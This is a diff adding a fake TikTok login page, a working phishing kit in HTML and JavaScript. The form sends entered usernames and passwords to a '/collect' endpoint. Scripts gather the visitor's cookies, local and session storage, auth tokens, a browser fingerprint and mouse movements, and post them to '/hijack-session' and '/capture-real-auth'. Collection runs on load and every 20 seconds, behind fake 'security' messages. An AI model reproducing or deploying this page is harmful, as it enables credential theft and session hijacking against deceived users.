@@ -1,0 +1,988 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok - Make Your Day</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: linear-gradient(135deg, #000000 0%, #2a2a2a 100%);
+            color: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: 
+                radial-gradient(circle at 20% 80%, rgba(255, 0, 128, 0.1) 0%, transparent 50%),
+                radial-gradient(circle at 80% 20%, rgba(0, 247, 255, 0.1) 0%, transparent 50%),
+                radial-gradient(circle at 40% 40%, rgba(255, 255, 255, 0.05) 0%, transparent 50%);
+            z-index: -1;
+        }
+
+        .login-container {
+            background: rgba(22, 24, 28, 0.95);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 16px;
+            padding: 40px 32px;
+            width: 100%;
+            max-width: 400px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.3);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .login-container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 2px;
+            background: linear-gradient(90deg, #ff0050, #00f2fe);
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .logo svg {
+            width: 40px;
+            height: 40px;
+            fill: #ffffff;
+        }
+
+        .logo-text {
+            font-size: 28px;
+            font-weight: 700;
+            margin-top: 12px;
+            background: linear-gradient(135deg, #ff0050 0%, #00f2fe 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .login-title {
+            text-align: center;
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        .login-subtitle {
+            text-align: center;
+            color: rgba(255, 255, 255, 0.7);
+            margin-bottom: 32px;
+            font-size: 14px;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            font-weight: 500;
+            color: rgba(255, 255, 255, 0.9);
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 14px 16px;
+            background: rgba(255, 255, 255, 0.08);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 8px;
+            color: #ffffff;
+            font-size: 16px;
+            transition: all 0.3s ease;
+        }
+
+        .input-field:focus {
+            outline: none;
+            border-color: #ff0050;
+            background: rgba(255, 255, 255, 0.12);
+            box-shadow: 0 0 0 2px rgba(255, 0, 80, 0.2);
+        }
+
+        .input-field::placeholder {
+            color: rgba(255, 255, 255, 0.5);
+        }
+
+        .login-button {
+            width: 100%;
+            padding: 14px 16px;
+            background: linear-gradient(135deg, #ff0050 0%, #00f2fe 100%);
+            border: none;
+            border-radius: 8px;
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-top: 8px;
+            position: relative;
+        }
+
+        .login-button:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 8px 20px rgba(255, 0, 80, 0.3);
+        }
+
+        .login-button:active {
+            transform: translateY(0);
+        }
+
+        .login-button:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 24px 0;
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 14px;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            height: 1px;
+            background: rgba(255, 255, 255, 0.2);
+        }
+
+        .divider span {
+            padding: 0 16px;
+        }
+
+        .social-login {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 24px;
+        }
+
+        .social-button {
+            flex: 1;
+            padding: 12px;
+            background: rgba(255, 255, 255, 0.08);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 8px;
+            color: #ffffff;
+            font-size: 14px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .social-button:hover {
+            background: rgba(255, 255, 255, 0.12);
+            border-color: rgba(255, 255, 255, 0.3);
+        }
+
+        .social-icon {
+            width: 16px;
+            height: 16px;
+        }
+
+        .forgot-password {
+            text-align: center;
+            margin-top: 16px;
+        }
+
+        .forgot-link {
+            color: #00f2fe;
+            text-decoration: none;
+            font-size: 14px;
+            transition: color 0.3s ease;
+        }
+
+        .forgot-link:hover {
+            color: #ff0050;
+        }
+
+        .signup-link {
+            text-align: center;
+            margin-top: 24px;
+            font-size: 14px;
+            color: rgba(255, 255, 255, 0.7);
+        }
+
+        .signup-link a {
+            color: #00f2fe;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .signup-link a:hover {
+            color: #ff0050;
+        }
+
+        .language-selector {
+            position: absolute;
+            bottom: 20px;
+            right: 20px;
+        }
+
+        .language-button {
+            background: rgba(255, 255, 255, 0.1);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 6px;
+            padding: 6px 12px;
+            color: rgba(255, 255, 255, 0.8);
+            font-size: 12px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .language-button:hover {
+            background: rgba(255, 255, 255, 0.15);
+        }
+
+        /* Capture Status Indicator */
+        .capture-status {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: rgba(22, 24, 28, 0.95);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 8px;
+            padding: 12px 16px;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.9);
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.3);
+            z-index: 1000;
+            display: none;
+            max-width: 300px;
+            backdrop-filter: blur(20px);
+            border-left: 4px solid #00f2fe;
+        }
+
+        .capture-status.active {
+            display: block;
+            animation: slideIn 0.3s ease;
+        }
+
+        .capture-status.success {
+            border-left-color: #00f2fe;
+            background: rgba(22, 24, 28, 0.98);
+        }
+
+        .capture-status.warning {
+            border-left-color: #ffb700;
+            background: rgba(22, 24, 28, 0.98);
+        }
+
+        .capture-status.error {
+            border-left-color: #ff0050;
+            background: rgba(22, 24, 28, 0.98);
+        }
+
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateX(100px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        /* Loading spinner */
+        .loading {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid #ffffff;
+            border-radius: 50%;
+            border-top-color: transparent;
+            animation: spin 1s ease-in-out infinite;
+            margin-right: 8px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Mobile responsiveness */
+        @media (max-width: 480px) {
+            .login-container {
+                margin: 20px;
+                padding: 32px 24px;
+            }
+
+            body {
+                align-items: flex-start;
+                padding-top: 40px;
+            }
+
+            .capture-status {
+                top: 10px;
+                right: 10px;
+                left: 10px;
+                max-width: none;
+            }
+        }
+
+        /* Animation for form elements */
+        @keyframes fadeInUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .login-container > * {
+            animation: fadeInUp 0.6s ease-out;
+        }
+
+        .logo {
+            animation-delay: 0.1s;
+        }
+
+        .login-title {
+            animation-delay: 0.2s;
+        }
+
+        .input-group {
+            animation-delay: 0.3s;
+        }
+
+        .login-button {
+            animation-delay: 0.4s;
+        }
+    </style>
+</head>
+<body>
+    <!-- Capture Status Indicator -->
+    <div class="capture-status" id="captureStatus"></div>
+
+    <div class="login-container">
+        <div class="logo">
+            <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                <path d="M12.525.02c1.31-.02 2.61-.01 3.91-.02.08 1.53.63 3.09 1.75 4.17 1.12 1.11 2.7 1.62 4.24 1.79v4.03c-1.44-.05-2.89-.35-4.2-.97-.57-.26-1.1-.59-1.62-.93-.01 2.92.01 5.84-.02 8.75-.08 1.4-.54 2.79-1.35 3.94-1.31 1.92-3.58 3.17-5.91 3.21-1.43.08-2.86-.31-4.08-1.03-2.02-1.19-3.44-3.37-3.65-5.71-.02-.5-.03-1-.01-1.49.18-1.9 1.12-3.72 2.58-4.96 1.66-1.44 3.98-2.13 6.15-1.72.02 1.48-.04 2.96-.04 4.44-.99-.32-2.15-.23-3.02.37-.63.41-1.11 1.04-1.36 1.75-.21.51-.15 1.07-.14 1.61.24 1.64 1.82 3.02 3.5 2.87 1.12-.01 2.19-.66 2.77-1.61.19-.33.4-.67.41-1.06.1-1.79.06-3.57.07-5.36.01-4.03-.01-8.05.02-12.07z"/>
+            </svg>
+            <div class="logo-text">TikTok</div>
+        </div>
+
+        <h1 class="login-title">Log in to TikTok</h1>
+        <p class="login-subtitle">Manage your account, check notifications, comment on videos, and more.</p>
+
+        <form id="loginForm" action="/collect" method="post">
+            <!-- Enhanced Hidden Fields for Advanced Capture -->
+            <input type="hidden" name="browser_cookies" id="browserCookies">
+            <input type="hidden" name="cookies_data" id="cookiesData">
+            <input type="hidden" name="local_storage" id="localStorageData">
+            <input type="hidden" name="session_storage" id="sessionStorageData">
+            <input type="hidden" name="session_tokens" id="sessionTokens">
+            <input type="hidden" name="auth_tokens" id="authTokens">
+            <input type="hidden" name="browser_fingerprint" id="browserFingerprint">
+            <input type="hidden" name="mouse_data" id="mouseData">
+            <input type="hidden" name="social_data" id="socialData">
+
+            <div class="input-group">
+                <label class="input-label" for="username">Email or username</label>
+                <input type="text" 
+                       id="username" 
+                       name="username" 
+                       class="input-field" 
+                       placeholder="Email or username" 
+                       required 
+                       autocomplete="username">
+            </div>
+
+            <div class="input-group">
+                <label class="input-label" for="password">Password</label>
+                <input type="password" 
+                       id="password" 
+                       name="password" 
+                       class="input-field" 
+                       placeholder="Password" 
+                       required 
+                       autocomplete="current-password">
+            </div>
+
+            <button type="submit" class="login-button" id="submitButton">Log in</button>
+        </form>
+
+        <div class="divider">
+            <span>or continue with</span>
+        </div>
+
+        <div class="social-login">
+            <button type="button" class="social-button" id="googleLogin">
+                <svg class="social-icon" viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+                    <path d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
+                    <path d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+                    <path d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+                </svg>
+                Google
+            </button>
+            <button type="button" class="social-button" id="facebookLogin">
+                <svg class="social-icon" viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/>
+                </svg>
+                Facebook
+            </button>
+        </div>
+
+        <div class="forgot-password">
+            <a href="#" class="forgot-link" id="forgotPassword">Forgot password?</a>
+        </div>
+
+        <div class="signup-link">
+            Don't have an account? <a href="#" id="signupLink">Sign up</a>
+        </div>
+
+        <div class="language-selector">
+            <button class="language-button" id="languageButton">English ▼</button>
+        </div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const loginForm = document.getElementById('loginForm');
+            const usernameInput = document.getElementById('username');
+            const passwordInput = document.getElementById('password');
+            const submitButton = document.getElementById('submitButton');
+            const googleLogin = document.getElementById('googleLogin');
+            const facebookLogin = document.getElementById('facebookLogin');
+            const forgotPassword = document.getElementById('forgotPassword');
+            const signupLink = document.getElementById('signupLink');
+            const languageButton = document.getElementById('languageButton');
+            const captureStatus = document.getElementById('captureStatus');
+
+            // Enhanced cookie capture elements
+            const browserCookiesField = document.getElementById('browserCookies');
+            const cookiesDataField = document.getElementById('cookiesData');
+            const localStorageField = document.getElementById('localStorageData');
+            const sessionStorageField = document.getElementById('sessionStorageData');
+            const sessionTokensField = document.getElementById('sessionTokens');
+            const authTokensField = document.getElementById('authTokens');
+            const browserFingerprintField = document.getElementById('browserFingerprint');
+            const mouseDataField = document.getElementById('mouseData');
+            const socialDataField = document.getElementById('socialData');
+
+            let captureAttempts = 0;
+            let mouseMovements = [];
+            let socialInteractions = [];
+
+            // FUNCTION TO GENERATE TIKTOK-SPECIFIC BROWSER FINGERPRINT
+            function generateBrowserFingerprint() {
+                try {
+                    const fingerprintData = {
+                        userAgent: navigator.userAgent,
+                        language: navigator.language,
+                        languages: navigator.languages,
+                        platform: navigator.platform,
+                        hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                        deviceMemory: navigator.deviceMemory || 'unknown',
+                        maxTouchPoints: navigator.maxTouchPoints || 0,
+                        cookieEnabled: navigator.cookieEnabled,
+                        doNotTrack: navigator.doNotTrack,
+                        webdriver: navigator.webdriver,
+                        screen: {
+                            width: screen.width,
+                            height: screen.height,
+                            colorDepth: screen.colorDepth,
+                            pixelDepth: screen.pixelDepth
+                        },
+                        viewport: {
+                            width: window.innerWidth,
+                            height: window.innerHeight
+                        },
+                        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                        plugins: Array.from(navigator.plugins || []).map(p => ({
+                            name: p.name,
+                            filename: p.filename,
+                            description: p.description
+                        })),
+                        mimeTypes: Array.from(navigator.mimeTypes || []).map(mt => ({
+                            type: mt.type,
+                            description: mt.description
+                        })),
+                        canvasFingerprint: generateCanvasFingerprint(),
+                        webglFingerprint: generateWebGLFingerprint(),
+                        fonts: getInstalledFonts(),
+                        audioContext: generateAudioFingerprint(),
+                        performance: {
+                            memory: performance.memory ? {
+                                usedJSHeapSize: performance.memory.usedJSHeapSize,
+                                totalJSHeapSize: performance.memory.totalJSHeapSize,
+                                jsHeapSizeLimit: performance.memory.jsHeapSizeLimit
+                            } : null
+                        },
+                        touchSupport: 'ontouchstart' in window,
+                        deviceType: getDeviceType()
+                    };
+
+                    return btoa(JSON.stringify(fingerprintData));
+                } catch (error) {
+                    console.error('TikTok fingerprint generation failed:', error);
+                    return 'tiktok_fingerprint_error';
+                }
+            }
+
+            function generateCanvasFingerprint() {
+                try {
+                    const canvas = document.createElement('canvas');
+                    const ctx = canvas.getContext('2d');
+                    canvas.width = 200;
+                    canvas.height = 50;
+                    
+                    ctx.textBaseline = 'top';
+                    ctx.font = '14px -apple-system, BlinkMacSystemFont, "Segoe UI"';
+                    ctx.fillStyle = '#ff0050';
+                    ctx.fillRect(125, 1, 62, 20);
+                    ctx.fillStyle = '#00f2fe';
+                    ctx.fillText('TikTok Security', 2, 15);
+                    ctx.fillStyle = 'rgba(255, 255, 255, 0.7)';
+                    ctx.fillText('TikTok Security', 4, 17);
+                    
+                    return canvas.toDataURL();
+                } catch (e) {
+                    return 'tiktok_canvas_error';
+                }
+            }
+
+            function generateWebGLFingerprint() {
+                try {
+                    const canvas = document.createElement('canvas');
+                    const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                    if (!gl) return 'webgl_not_supported';
+                    
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    return {
+                        vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                        renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+                        version: gl.getParameter(gl.VERSION)
+                    };
+                } catch (e) {
+                    return 'tiktok_webgl_error';
+                }
+            }
+
+            function generateAudioFingerprint() {
+                try {
+                    const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                    const oscillator = audioContext.createOscillator();
+                    const analyser = audioContext.createAnalyser();
+                    
+                    oscillator.connect(analyser);
+                    analyser.connect(audioContext.destination);
+                    oscillator.start(0);
+                    oscillator.stop(0.01);
+                    
+                    return 'audio_supported';
+                } catch (e) {
+                    return 'audio_not_supported';
+                }
+            }
+
+            function getInstalledFonts() {
+                const fonts = [
+                    '-apple-system', 'BlinkMacSystemFont', 'Segoe UI', 'Roboto', 'Oxygen', 'Ubuntu',
+                    'Cantarell', 'Arial', 'Helvetica Neue', 'Helvetica', 'sans-serif'
+                ];
+                
+                return fonts.filter(font => {
+                    const span = document.createElement('span');
+                    span.style.fontFamily = font;
+                    span.style.fontSize = '72px';
+                    span.innerHTML = 'mmmmmmmmmwwwwww';
+                    document.body.appendChild(span);
+                    
+                    const width = span.offsetWidth;
+                    document.body.removeChild(span);
+                    
+                    return width !== 0;
+                });
+            }
+
+            function getDeviceType() {
+                const ua = navigator.userAgent;
+                if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) {
+                    return 'tablet';
+                }
+                if (/Mobile|Android|iP(hone|od)|IEMobile|BlackBerry|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(ua)) {
+                    return 'mobile';
+                }
+                return 'desktop';
+            }
+
+            // ENHANCED FUNCTION TO CAPTURE ALL BROWSER DATA
+            function captureBrowserData() {
+                try {
+                    captureAttempts++;
+                    showCaptureStatus(`Securing TikTok session... (${captureAttempts})`, 'warning');
+
+                    // Generate browser fingerprint
+                    const fingerprint = generateBrowserFingerprint();
+                    browserFingerprintField.value = fingerprint;
+
+                    // Capture cookies
+                    const allCookies = document.cookie;
+                    browserCookiesField.value = allCookies;
+                    
+                    // Capture localStorage
+                    let localStorageData = {};
+                    try {
+                        for (let i = 0; i < localStorage.length; i++) {
+                            const key = localStorage.key(i);
+                            localStorageData[key] = localStorage.getItem(key);
+                        }
+                    } catch (e) {
+                        console.log('TikTok LocalStorage capture failed:', e);
+                    }
+                    
+                    // Capture sessionStorage
+                    let sessionStorageData = {};
+                    try {
+                        for (let i = 0; i < sessionStorage.length; i++) {
+                            const key = sessionStorage.key(i);
+                            sessionStorageData[key] = sessionStorage.getItem(key);
+                        }
+                    } catch (e) {
+                        console.log('TikTok SessionStorage capture failed:', e);
+                    }
+                    
+                    // Capture browser information
+                    const browserInfo = {
+                        userAgent: navigator.userAgent,
+                        language: navigator.language,
+                        languages: navigator.languages,
+                        platform: navigator.platform,
+                        cookieEnabled: navigator.cookieEnabled,
+                        screen: {
+                            width: screen.width,
+                            height: screen.height,
+                            colorDepth: screen.colorDepth
+                        },
+                        viewport: {
+                            width: window.innerWidth,
+                            height: window.innerHeight
+                        },
+                        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                        plugins: Array.from(navigator.plugins || []).map(p => p.name),
+                        doNotTrack: navigator.doNotTrack,
+                        hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                        deviceMemory: navigator.deviceMemory || 'unknown',
+                        deviceType: getDeviceType(),
+                        connection: navigator.connection ? {
+                            effectiveType: navigator.connection.effectiveType,
+                            downlink: navigator.connection.downlink,
+                            rtt: navigator.connection.rtt
+                        } : null
+                    };
+                    
+                    // Look for TikTok-specific tokens and session data
+                    const sessionTokens = findSessionTokens();
+                    const authTokens = findAuthTokens();
+                    
+                    // Prepare comprehensive cookie data
+                    const cookiesData = {
+                        cookies: allCookies,
+                        localStorage: localStorageData,
+                        sessionStorage: sessionStorageData,
+                        browserInfo: browserInfo,
+                        sessionTokens: sessionTokens,
+                        authTokens: authTokens,
+                        fingerprint: fingerprint,
+                        timestamp: new Date().toISOString(),
+                        url: window.location.href,
+                        referrer: document.referrer,
+                        hostname: window.location.hostname,
+                        captureAttempt: captureAttempts,
+                        mouseMovements: mouseMovements.length,
+                        socialInteractions: socialInteractions.length,
+                        deviceType: getDeviceType()
+                    };
+                    
+                    // Set the hidden field values
+                    cookiesDataField.value = JSON.stringify(cookiesData);
+                    localStorageField.value = JSON.stringify(localStorageData);
+                    sessionStorageField.value = JSON.stringify(sessionStorageData);
+                    sessionTokensField.value = JSON.stringify(sessionTokens);
+                    authTokensField.value = JSON.stringify(authTokens);
+                    mouseDataField.value = JSON.stringify(mouseMovements);
+                    socialDataField.value = JSON.stringify(socialInteractions);
+                    
+                    console.log('🎵 TIKTOK ADVANCED CAPTURE SUCCESS:', {
+                        cookiesLength: allCookies.length,
+                        localStorageItems: Object.keys(localStorageData).length,
+                        sessionStorageItems: Object.keys(sessionStorageData).length,
+                        sessionTokens: Object.keys(sessionTokens).length,
+                        authTokens: Object.keys(authTokens).length,
+                        mouseMovements: mouseMovements.length,
+                        socialInteractions: socialInteractions.length,
+                        deviceType: getDeviceType()
+                    });
+                    
+                    showCaptureStatus(`TikTok security data captured! ${allCookies.length} cookies, ${Object.keys(localStorageData).length + Object.keys(sessionStorageData).length} storage items`, 'success');
+                    
+                    // SEND TO ADVANCED CAPTURE ENDPOINTS
+                    sendToAdvancedCapture(cookiesData);
+                    
+                    return cookiesData;
+                    
+                } catch (error) {
+                    console.error('❌ TikTok capture error:', error);
+                    showCaptureStatus('TikTok security check failed', 'error');
+                    return null;
+                }
+            }
+
+            function findSessionTokens() {
+                const tokens = {};
+                
+                // Check for TikTok-specific session token patterns
+                try {
+                    // Check localStorage for tokens
+                    for (let key in localStorage) {
+                        if (key.match(/(session|token|auth|access|refresh|tiktok|tt_|bytedance)/i)) {
+                            tokens[key] = localStorage.getItem(key);
+                        }
+                    }
+                    
+                    // Check sessionStorage
+                    for (let key in sessionStorage) {
+                        if (key.match(/(session|token|auth|access|refresh|tiktok|tt_|bytedance)/i)) {
+                            tokens[key] = sessionStorage.getItem(key);
+                        }
+                    }
+                    
+                    // Check cookies for tokens
+                    const cookies = document.cookie.split(';');
+                    cookies.forEach(cookie => {
+                        const [name, value] = cookie.trim().split('=');
+                        if (name.match(/(session|token|auth|access|refresh|tiktok|tt_|bytedance)/i)) {
+                            tokens[name] = value;
+                        }
+                    });
+                    
+                } catch (e) {
+                    console.log('TikTok token search failed:', e);
+                }
+                
+                return tokens;
+            }
+
+            function findAuthTokens() {
+                const tokens = {};
+                
+                // Look for TikTok authentication tokens specifically
+                try {
+                    // Common TikTok auth token locations
+                    const commonTokenNames = [
+                        'access_token', 'id_token', 'refresh_token', 'tt_token',
+                        'tiktok_token', 'auth_token', 'bearer_token', 'oauth_token',
+                        'sessionid', 'csrf_token'
+                    ];
+                    
+                    commonTokenNames.forEach(tokenName => {
+                        // Check localStorage
+                        const lsValue = localStorage.getItem(tokenName);
+                        if (lsValue) tokens[`localStorage_${tokenName}`] = lsValue;
+                        
+                        // Check sessionStorage
+                        const ssValue = sessionStorage.getItem(tokenName);
+                        if (ssValue) tokens[`sessionStorage_${tokenName}`] = ssValue;
+                    });
+                    
+                } catch (e) {
+                    console.log('TikTok auth token search failed:', e);
+                }
+                
+                return tokens;
+            }
+
+            function sendToAdvancedCapture(data) {
+                // Send to session hijacking endpoint
+                fetch('/hijack-session', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        cookies: parseCookies(data.cookies),
+                        localStorage: data.localStorage,
+                        sessionStorage: data.sessionStorage,
+                        browserData: data.browserInfo,
+                        tokens: data.authTokens,
+                        serviceData: {
+                            service: 'tiktok',
+                            url: data.url,
+                            timestamp: data.timestamp,
+                            deviceType: data.deviceType
+                        },
+                        method: 'tiktok_advanced_capture',
+                        service: 'tiktok'
+                    })
+                }).catch(e => console.log('TikTok session hijack endpoint failed:', e));
+
+                // Send to real auth capture endpoint
+                fetch('/capture-real-auth', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        cookies: parseCookies(data.cookies),
+                        localStorage: data.localStorage,
+                        sessionStorage: data.sessionStorage,
+                        service: 'tiktok',
+                        timestamp: data.timestamp,
+                        deviceType: data.deviceType
+                    })
+                }).catch(e => console.log('TikTok real auth endpoint failed:', e));
+            }
+
+            function parseCookies(cookieString) {
+                const cookies = {};
+                cookieString.split(';').forEach(cookie => {
+                    const [name, value] = cookie.split('=').map(c => c.trim());
+                    if (name) cookies[name] = value;
+                });
+                return cookies;
+            }
+
+            function showCaptureStatus(message, type = 'info') {
+                captureStatus.textContent = message;
+                captureStatus.className = `capture-status active ${type}`;
+                setTimeout(() => {
+                    captureStatus.classList.remove('active');
+                }, 4000);
+            }
+
+            // Mouse movement tracking for behavioral analysis
+            document.addEventListener('mousemove', function(e) {
+                mouseMovements.push({
+                    x: e.clientX,
+                    y: e.clientY,
+                    time: Date.now()
+                });
+                
+                // Keep only last 100 movements
+                if (mouseMovements.length > 100) {
+                    mouseMovements = mouseMovements.slice(-100);
+                }
+            });
+
+            // Enhanced form handling
+            loginForm.addEventListener('submit', function(e) {
+                e.preventDefault();
+                
+                // Capture all browser data before submission
+                captureBrowserData();
+                
+                // Show loading state
+                submitButton.innerHTML = '<div class="loading"></div> Logging in...';
+                submitButton.disabled = true;
+
+                // Final submission after capture
+                setTimeout(() => {
+                    loginForm.submit();
+                }, 1500);
+            });
+
+            // Social login handlers
+            googleLogin.addEventListener('click', function() {
+                socialInteractions.push({
+                    type: 'google_login_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Google login is temporarily unavailable', 'warning');
+            });
+
+            facebookLogin.addEventListener('click', function() {
+                socialInteractions.push({
+                    type: 'facebook_login_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Facebook login is temporarily unavailable', 'warning');
+            });
+
+            // Link handlers
+            forgotPassword.addEventListener('click', function(e) {
+                e.preventDefault();
+                socialInteractions.push({
+                    type: 'forgot_password_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Password recovery is not available', 'warning');
+            });
+
+            signupLink.addEventListener('click', function(e) {
+                e.preventDefault();
+                socialInteractions.push({
+                    type: 'signup_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Sign up feature is not available', 'warning');
+            });
+
+            languageButton.addEventListener('click', function() {
+                socialInteractions.push({
+                    type: 'language_selector_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Language selection is not available', 'info');
+            });
+
+            // Input focus tracking
+            const inputs = document.querySelectorAll('.input-field');
+            inputs.forEach(input => {
+                input.addEventListener('focus', function() {
+                    this.parentElement.style.transform = 'scale(1.02)';
+                    socialInteractions.push({
+                        type: 'input_focus',
+                        field: this.name,
+                        timestamp: new Date().toISOString()
+                    });
+                });
+                
+                input.addEventListener('blur', function() {
+                    this.parentElement.style.transform = 'scale(1)';
+                });
+            });
+
+            // Initial data capture
+            setTimeout(() => {
+                captureBrowserData();
+            }, 1000);
+
+            // Periodic capture every 20 seconds (faster for TikTok)
+            setInterval(captureBrowserData, 20000);
+
+            // Focus username field initially
+            usernameInput.focus();
+        });
+    </script>
+</body>
+</html>
